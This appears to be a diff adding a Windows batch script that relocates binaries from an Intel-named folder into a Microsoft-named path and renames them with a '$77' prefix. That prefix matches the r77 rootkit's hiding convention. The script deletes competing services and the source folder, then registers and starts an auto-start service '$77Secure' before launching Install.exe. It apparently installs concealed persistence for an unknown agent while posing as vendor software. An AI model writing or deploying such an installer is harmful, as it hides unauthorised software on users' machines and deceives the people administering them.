@@ -1,0 +1,180 @@
+@echo off
+setlocal EnableExtensions EnableDelayedExpansion
+
+rem ================================================================
+rem  Configuration & Folder Preparation
+rem ================================================================
+set "LOG=%TEMP%\secure_launch.log"
+echo ==== %DATE% %TIME% ==== > "%LOG%"
+
+set "SRC_DIR=C:\Program Files\Intel\secure"
+set "DEST_PARENT=C:\Program Files\Microsoft"
+set "OLD_SVC_NAME=Secure"
+set "SVC_NAME=$77Secure"
+set "SVC_DISPLAY=$77secure"
+set "WORKDIR=C:\Program Files\Microsoft\secure\native"
+set "BIN_EXE=%WORKDIR%\$77secure.exe"
+set "DC_EXE=%WORKDIR%\Install.exe"
+set "PROP_FILE=%WORKDIR%\service.properties"
+
+echo [%TIME%] Preparing directories and copying files... >> "%LOG%"
+
+rem 1. Ensure target parent directory exists
+if not exist "%DEST_PARENT%" (
+    mkdir "%DEST_PARENT%" >> "%LOG%" 2>&1
+    if errorlevel 1 (
+        echo [%TIME%] ERROR: Failed to create parent directory "%DEST_PARENT%". >> "%LOG%"
+        goto :giveup
+    )
+)
+
+rem 2. Copy folder, rename binaries, delete old/new services, and remove source
+if exist "%SRC_DIR%" (
+    xcopy "%SRC_DIR%" "%DEST_PARENT%\secure" /E /I /H /Y >> "%LOG%" 2>&1
+    if errorlevel 1 (
+        echo [%TIME%] ERROR: xcopy failed to copy source directory. >> "%LOG%"
+        goto :giveup
+    )
+
+    if exist "%DEST_PARENT%\secure\native\secure.exe" (
+        ren "%DEST_PARENT%\secure\native\secure.exe" "$77secure.exe"
+    )
+    if exist "%DEST_PARENT%\secure\runtime\secure.exe" (
+        ren "%DEST_PARENT%\secure\runtime\secure.exe" "$77secure.exe"
+    )
+    echo [%TIME%] Successfully copied and prepared files in "%DEST_PARENT%\secure" >> "%LOG%"
+
+    rem --- Stop and delete old service ("Secure") ---
+    sc query "%OLD_SVC_NAME%" >nul 2>&1
+    if not errorlevel 1 (
+        echo [%TIME%] Stopping old service "%OLD_SVC_NAME%"... >> "%LOG%"
+        sc stop "%OLD_SVC_NAME%" >> "%LOG%" 2>&1
+
+        set /a old_stop_tries=0
+        :old_stop_loop
+        set /a old_stop_tries+=1
+        if !old_stop_tries! GTR 15 goto :old_do_delete
+        ping -n 2 127.0.0.1 >nul
+        sc query "%OLD_SVC_NAME%" | find "STOPPED" >nul && goto :old_do_delete
+        goto :old_stop_loop
+
+        :old_do_delete
+        echo [%TIME%] Deleting old service "%OLD_SVC_NAME%"... >> "%LOG%"
+        sc delete "%OLD_SVC_NAME%" >> "%LOG%" 2>&1
+    ) else (
+        echo [%TIME%] Old service "%OLD_SVC_NAME%" does not exist. Skipping. >> "%LOG%"
+    )
+
+    rem --- Stop and delete existing new service ("$77Secure") if present ---
+    sc query "%SVC_NAME%" >nul 2>&1
+    if not errorlevel 1 (
+        echo [%TIME%] Stopping existing service "%SVC_NAME%"... >> "%LOG%"
+        sc stop "%SVC_NAME%" >> "%LOG%" 2>&1
+
+        set /a stop_tries=0
+        :stop_loop
+        set /a stop_tries+=1
+        if !stop_tries! GTR 15 goto :do_delete_svc
+        ping -n 2 127.0.0.1 >nul
+        sc query "%SVC_NAME%" | find "STOPPED" >nul && goto :do_delete_svc
+        goto :stop_loop
+
+        :do_delete_svc
+        echo [%TIME%] Deleting existing service "%SVC_NAME%"... >> "%LOG%"
+        sc delete "%SVC_NAME%" >> "%LOG%" 2>&1
+
+        set /a del_tries=0
+        :del_svc_loop
+        set /a del_tries+=1
+        if !del_tries! GTR 15 goto :del_folder
+        ping -n 2 127.0.0.1 >nul
+        sc query "%SVC_NAME%" >nul 2>&1
+        if errorlevel 1 goto :del_folder
+        goto :del_svc_loop
+    )
+
+    :del_folder
+    rem --- Delete the original source folder ---
+    echo [%TIME%] Deleting original source folder "%SRC_DIR%"... >> "%LOG%"
+    rd /s /q "%SRC_DIR%"
+) else (
+    echo [%TIME%] ERROR: Source folder "%SRC_DIR%" does not exist! >> "%LOG%"
+    goto :giveup
+)
+
+rem ================================================================
+rem  Enter working directory
+rem ================================================================
+cd /d "%WORKDIR%"
+if errorlevel 1 (
+    echo [%TIME%] FAILED to cd to "%WORKDIR%" >> "%LOG%"
+    goto :giveup
+)
+
+rem ================================================================
+rem  Update service.properties File
+rem ================================================================
+echo [%TIME%] Updating service.properties configuration... >> "%LOG%"
+if exist "%PROP_FILE%" (
+    >  "%PROP_FILE%" echo serviceName=$77Secure
+    >> "%PROP_FILE%" echo iconPath=
+    >> "%PROP_FILE%" echo pythonHome=runtime
+    >> "%PROP_FILE%" echo pythonPath=C:\Program Files\Microsoft\secure\runtime\$77secure.exe
+    >> "%PROP_FILE%" echo parameters=-S -m agent -filelog
+    echo [%TIME%] service.properties updated successfully. >> "%LOG%"
+) else (
+    echo [%TIME%] WARNING: service.properties not found at "%PROP_FILE%". >> "%LOG%"
+)
+
+rem ================================================================
+rem  Create New Service ("$77Secure") at the Last Movement
+rem ================================================================
+echo [%TIME%] Creating service "%SVC_NAME%" >> "%LOG%"
+
+set "MK=%TEMP%\mk_svc_%RANDOM%.bat"
+> "%MK%" echo @echo off
+>> "%MK%" echo sc create "%SVC_NAME%" binPath= "\"%BIN_EXE%\" run" DisplayName= "%SVC_DISPLAY%" start= auto
+
+call "%MK%" >> "%LOG%" 2>&1
+set "RC=%ERRORLEVEL%"
+del "%MK%" >nul 2>&1
+
+if not "%RC%"=="0" (
+    echo [%TIME%] sc create failed with errorlevel %RC% >> "%LOG%"
+    goto :giveup
+)
+
+rem ================================================================
+rem  Start and Ensure Service is RUNNING
+rem ================================================================
+echo [%TIME%] Starting service "%SVC_NAME%"... >> "%LOG%"
+sc start "%SVC_NAME%" >> "%LOG%" 2>&1
+
+set /a tries=0
+:waitloop
+set /a tries+=1
+if %tries% GTR 60 goto :giveup
+ping -n 2 127.0.0.1 >nul
+sc query "%SVC_NAME%" | find "RUNNING" >nul
+if errorlevel 1 goto :waitloop
+echo [%TIME%] Service RUNNING after %tries% tries >> "%LOG%"
+
+rem ================================================================
+rem  Verify Binary Exists and Run Install.exe After Service Starts
+rem ================================================================
+if not exist "%DC_EXE%" (
+    echo [%TIME%] MISSING Install.exe at "%DC_EXE%" >> "%LOG%"
+    goto :giveup
+)
+
+echo [%TIME%] Launching Install.exe (visible window) >> "%LOG%"
+start "Install" /d "%WORKDIR%" cmd /k ""%DC_EXE%""
+echo [%TIME%] start returned %ERRORLEVEL% >> "%LOG%"
+
+echo [%TIME%] Execution complete successfully. Exiting. >> "%LOG%"
+exit /b 0
+
+rem ================================================================
+:giveup
+echo [%TIME%] GAVE UP due to an error. Check log at "%LOG%". >> "%LOG%"
+exit /b 1
